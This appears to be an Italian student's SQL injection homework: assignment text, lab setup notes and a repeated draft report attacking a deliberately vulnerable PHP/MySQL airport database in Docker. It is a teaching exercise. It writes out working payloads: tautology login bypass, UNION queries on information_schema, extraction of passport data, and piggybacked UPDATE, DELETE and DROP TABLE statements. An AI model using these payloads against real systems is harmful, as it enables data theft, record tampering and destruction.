@@ -1,0 +1,200 @@
+Traccia 2 - SQL Injection
+Realizzare un attacco di SQL injection [1] di tipo inband, basato su input dell’utente e che utilizzi
+una o più delle seguenti modalità: Tautologia, commento di fine riga; query piggybacked.
+Mediante l’injection di opportuni comandi mostrare che e’ possibile violare le tre proprietà CIA
+del database. Nello specifico, supponendo che il database e’ accessibile mediante un
+applicazione web vulnerabile e che l’attaccante non conosca la struttura delle database a priori:
+- Raccogliere informazioni sulla struttura del DB o sulla sua configurazione
+- Esfiltrare dati contenuti in una o piu’ tabelle del database
+- Modificare il contenuto del database, ad esempio modifica i valori di un campo
+all’interno di una tabella
+- Concellare di una o piu’ tabelle
+Suggerimenti:
+● Supponete che il database sia accessibile mediante una applicazione web, ad esempio
+una pagina Php che genera query al DB
+
+● Supponete che l’applicazione web sia vulnerabile (ad esempio non usi query
+parametrizzate o controlli sull’input)
+● Il database server ed il web server pussono essere emulati mediante docker container
+(o virtual mamchines)
+● Scegliere versioni del software (OS, DB, Php, etc...) che siano vulnerabili ad attacchi SQLi
+o disabilitare eventuali meccanismi di protezione.
+
+
+Scarica docker compose da desktop e attiva nelle impostazioni il supporto wsl
+
+Scarica da ubuntu docker compose
+
+Importa la cartella per creare database
+
+Al db si accede con localhost://8080
+
+sudo docker-compose up -d
+
+docker-compose down -v
+
+da web lancia sqli lasciando password vuoto cosi da dimostrare l'efficacia del commento -- a fine riga
+
+
+pdflatex main.tex                          
+biber main                                                                                             
+pdflatex main.tex
+pdflatex main.tex
+
+
+Il progetto si concentra sull'effettuare un attacco SQLi al Database di un piccolo aeroporto. 
+I dati sui voli sono gestiti da sistemi centrali Departure Control System e Air Traffic Management nei quali ogni aereoporto o compagnia aerea può accedere solo alla porzione di database che lo interessa. 
+Per i fini dell'homework i controlli di autorizzazione e autorizzazione di questi sistemi sarà minima e perciò non realistica.
+
+Per simulare l'ambiente da attaccare abbiamo utilizzato Docker Container sviluppando un piccolo database MySQL 8.0 e una pagina PHP per l'autenticazione.
+FOTO DB INTERO CON CAPTION
+
+In particolare verrà eseguita una query che restituirà in output ID, Username e Email dell'Utente che ha inserito correttamente la combinazione di Username e Password. 
+
+FOTO ACCESSO NORMALE
+
+La seguente query è vulnerabile a SQL Injection poichè gli input utente non sono parametrizzati e permette di inserire caratteri speciali. 
+$sql = "SELECT * FROM users WHERE username = '$username' AND password = '$password'";
+
+Ciò permette di testare un insieme di SQLi combinati per compromettere le tre proprietà CIA. 
+La simulazione sarà suddivisa in 3 fasi:
+    1) Confidentiality: L'attaccante utilizza una Tautologia e l'information schema come vettori di attacco per comprendere la struttura struttura del Database. La mancanza di controlli sull'accesso e un autenticazione forte permette di avviare l'SQL Injection.
+    2) Integrity: Attraverso query con commenti a fine riga e PiggyBacked è possibile entrare in possesso di dati sensibili presenti nelle tabelle e modificarli in base ai propri scopi malevoli. L'integrità dovrebbe assicurare che i dati siano corretti, coerenti e non alterati mediante ad esempio trigger e vincoli e sistemi di rilevamento di modifiche sospette che possano bloccare l'attività dell'utente malevolo e recuperare i dati compromessi con backup.
+    3) Availability: Iniettando query PiggyBacked è possibile modificare e eliminare dati violando la disponibilità. La quale deve garantire che i dati siano sempre accessibili.
+
+Ponendo di impersonificare un attaccante che non ha alcuna conoscenza della struttura e funzionamento del database, andiamo innanzitutto a verificarne la vulnerabilità.
+Per fare questo, andremo ad inserire dei caratteri speciali nella casella di inserimento del nome utente e, se l'input non viene filtrato correttamente, questi caratteri ci permetteranno di manipolare l'output dell'applicazione Web.
+Andando ad inserire il carattere ' seguito da uno spazio, andremo a troncare la stringa di testo dell'istruzione vulnerabile di elaborazione dell0input utente, ed andando a concatenare un nuovo comando che il DBMS andrà ad eseguire.
+Per evitare che la nuova istruzione vada in conflitto con l'eventuale restante testo presente nella riga di codice, inseriamo alla fine i caratteri -- seguito da uno spazio. In questo modo il DBMS interpreterà il resto della riga come un commento.
+
+Specificamente, andremo a testare questa vulnerabilità con una Tautologia, un istruzione condizionale che risolve volutamente una condizione sempre vera, in modo da rendere sempre vere le condizioni della clausola WHERE, bypassando in questo caso il controllo della password.
+
+Inviamo la seguente Tautologia che ci permette di ottenere l'intera tabella contenente i dati dei nomi utente, andando a bypassare il controllo della password andando ad iniettare un commento a fine riga:
+Supponiamo che vengano inseriti 
+    - username = "' OR '1'='1' -- " 
+    - password = " "
+La query diventa:
+    SELECT * FROM users WHERE username = '' OR '1'='1' -- ' AND password = '';
+
+Se il database risponde correttamente, significa che esiste la vulnerabilità nel controllo del nome utente e password, e possiamo usarla a nostro vantaggio, ad esempio otteniamo l'accesso senza conoscere la password.
+admin' -- (Skip password vulnerabilità basta solo conoscere username)
+
+FOTO TAUTOLOGIA OR
+
+Ottenere informazione sulla struttura del database
+
+Inviando specifiche richieste al DBMS con questa tecnica, possiamo ricostruire le informazioni utili a noi, analizzando le risposte del database a tali richieste.
+
+Procediamo iniettando Query PiggyBacked per ottenere maggiori informazioni sulla struttura del database, sfruttando la capacità del DBMS di eseguire diverse query in un unica riga di codice.
+
+Questa query ci permette di ottenere i nomi di ogni singola tabella interrogando la tabella information_schema, che contiene tutti i metadati del database.
+Questo attacco mostra un altra vulnerabilità del server: non ci sono adeguate misure di gestione dei permessi per l'accesso a determinati dati sensibili.
+' UNION SELECT NULL, table_name, NULL, NULL FROM information_schema.tables -- 
+
+Utilizzando la clausola WHERE possiamo filtrare l'output con solo le tabelle di nostro interesse.
+' UNION SELECT NULL, table_name, NULL, NULL FROM information_schema.tables WHERE table_schema=database() --  
+
+Adesso che abbiamo il quadro generale sulla struttura del database e sulla localizzazione dei dati sensibili, possiamo ipotizzare uno scenario di attacco verosimile.
+Un attaccante cerca di effettuare una sostituzione di persona per ottenere illecitamente un biglietto aereo.
+ 
+Questa query otteniamo i Nomi delle Colonne della Tabella contenente tutti i voli, biglietti e passeggeri. 
+' UNION SELECT NULL, column_name, NULL, NULL FROM information_schema.columns WHERE table_name='flights' -- 
+
+
+Notiamo che gli aeroporti di partenza e arrivo hanno nome rispettivamente departure_airport_id e arrival_airport_id, di conseguenza sono chiavi esterne. L'attaccante non è a conoscenza delle relazioni tra tabelle, ma può intuire che questi id potrebbero riferirsi alla tabella Airports. Proviamo a estrarre partenza e arrivo insieme al volo mediante join. 
+' UNION SELECT f.flight_id, da.name, aa.name, NULL FROM flights f JOIN airports da ON f.departure_airport_id = da.airport_id JOIN airports aa ON f.arrival_airport_id = aa.airport_id; --
+
+
+Poniamo di voler partire da Heathrow e arrivare a Fiumicino, notiamo che il volo disponibile ha id=3, quindi stampiamo i dettagli per poter individuare un possibile biglietto da manomettere. In particolare, utilizziamo i join per poter ottenre i dati dei passeggeri che hanno acquistato i biglietti per quel volo.
+' UNION SELECT NULL, CONCAT(p.passenger_id , ' | ', p.first_name , ' | ', p.last_name , ' | ', p.passport_number , ' | ', p.nationality, ' | ', b.seat_number, b.booking_date ), NULL, NULL FROM bookings b JOIN passengers p ON b.passenger_id = p.passenger_id WHERE b.flight_id = 3 -- 
+
+In questo modo l'attaccante ha tutte le informazioni necessarie per potersi sostituire al passeggero con id=3 compromettendo l'integrità del database.
+
+Sostiuiamo i dati della tabella passengers 
+' ; UPDATE passengers SET first_name = 'Dan', last_name = 'Cooper', passport_number = "Z87326189", nationality = 'USA' WHERE passenger_id=3; -- 
+
+' UNION SELECT NULL, CONCAT(passenger_id , ' | ', first_name , ' | ', last_name , ' | ', passport_number , ' | ', nationality), NULL, NULL FROM passengers WHERE passenger_id = 3 -- 
+
+
+Altre query piggybacked
+' ; DELETE FROM users WHERE id=1; -- 
+
+' ; DROP TABLE airports; -- 
+
+' ; INSERT INTO users (Username, Password, Email) VALUES ('Dan', 'Cooper', 'dan.cooper@gmail.com') --
+
+Altre query piggybacked
+
+Query che elimina un utente dalla tabella users:
+' ; DELETE FROM users WHERE id=1; -- 
+
+Rimuovere un intera tabella dal database:
+' ; DROP TABLE airports; -- 
+
+Inserire nuovi record nelle tabelle senza i permessi richiesti:
+' ; INSERT INTO users (Username, Password, Email) VALUES ('Dan', 'Cooper', 'dan.cooper@gmail.com') --
+
+
+
+
+
+
+
+
+
+
+------
+
+
+Ponendo di impersonarsi in un attaccante che non ha alcuna conoscenza della struttura e funzionamento del database andiamo innanzitutto a verificare la vulnerabilità.
+
+Inviamo una Tautologia che ci permette di ottenere l'intera tabella contenente i dati dei nomi utente, andando a bypassare il controllo della password andando ad iniettare un commento a fine riga:
+' OR '1'='1' -- (Tautologia restituisce tutte le righe della tabella users)
+
+Con la stessa tecnica otteniamo l'accesso senza conoscere la password.
+admin' -- (Skip password vulnerabilità basta solo conoscere username)
+
+
+Ottenere informazione sulla struttura del database
+
+Procediamo iniettando Query PiggyBacked per ottenere maggiori informazioni sulla struttura del db
+
+Questa query ci permette di ottenere i nomi di ogni singola tabella interrogando la information_schema.
+' UNION SELECT NULL, table_name, NULL, NULL FROM information_schema.tables -- 
+
+Utilizzando la clausola WHERE possiamo filtrare l'output con solo le tabelle di nostro interesse.
+' UNION SELECT NULL, table_name, NULL, NULL FROM information_schema.tables WHERE table_schema=database() --  
+
+Adesso possiamo ipotizzare uno use-case verosimile. Un attaccante cerca di effettuare una sostituzione di persona per ottenere illecitamente un biglietto aereo.
+ 
+Questa query otteniamo i Nomi delle Colonne della Tabella contenente tutti i voli, biglietti e passeggeri. 
+' UNION SELECT NULL, column_name, NULL, NULL FROM information_schema.columns WHERE table_name='flights' -- 
+
+
+Notiamo che gli aeroporti di partenza e arrivo hanno nome rispettivamente departure_airport_id e arrival_airport_id, di conseguenza sono chiavi esterne. L'attaccante non ha conoscenza delle relazioni tra tabelle ma può intuire che questi id potrebbero riferirsi alla tabella airports. Proviamo a estrarre partenza e arrivo insieme al volo mediante join. 
+
+
+' UNION SELECT f.flight_id, da.name, aa.name, NULL FROM flights f JOIN airports da ON f.departure_airport_id = da.airport_id JOIN airports aa ON f.arrival_airport_id = aa.airport_id; -- 
+
+Poniamo di voler partire da Heathrow e arrivare a Fiumicino, notiamo che il volo disponibile ha id=3 quindi stampiamo i dettagli per poter individuare un possibile biglietto da manomettere. In particolare utilizziamo i join per poter ottenre i dati dei passeggeri che hanno acquistato i biglietti per quel volo.
+' UNION SELECT NULL, CONCAT(p.passenger_id , ' | ', p.first_name , ' | ', p.last_name , ' | ', p.passport_number , ' | ', p.nationality, ' | ', b.seat_number, b.booking_date ), NULL, NULL FROM bookings b JOIN passengers p ON b.passenger_id = p.passenger_id WHERE b.flight_id = 3 -- 
+
+
+In questo modo l'attaccante ha tutte le informazioni necessarie per potersi sostituire al passeggero con id=3 compromettendo l'integrità del database.
+
+Sostiuiamo i dati della tabella passengers 
+' ; UPDATE passengers SET first_name = 'Dan', last_name = 'Cooper', passport_number = "Z87326189", nationality = 'USA' WHERE passenger_id=3; -- 
+
+
+' UNION SELECT NULL, CONCAT(passenger_id , ' | ', first_name , ' | ', last_name , ' | ', passport_number , ' | ', nationality), NULL, NULL FROM passengers WHERE passenger_id = 3 -- 
+
+
+Altri piggybacked
+' ; DELETE FROM users WHERE id=1; -- 
+
+' ; DROP TABLE airports; -- 
+
+' ; INSERT INTO users (Username, Password, Email) VALUES ('Dan', 'Cooper', 'dan.cooper@gmail.com') -- 
+
+
+NOTA: Ricorda di inserire lo spazio dopo il commento --, altrimenti si concatena con l'apice della password nella query precostruita e va in errore.
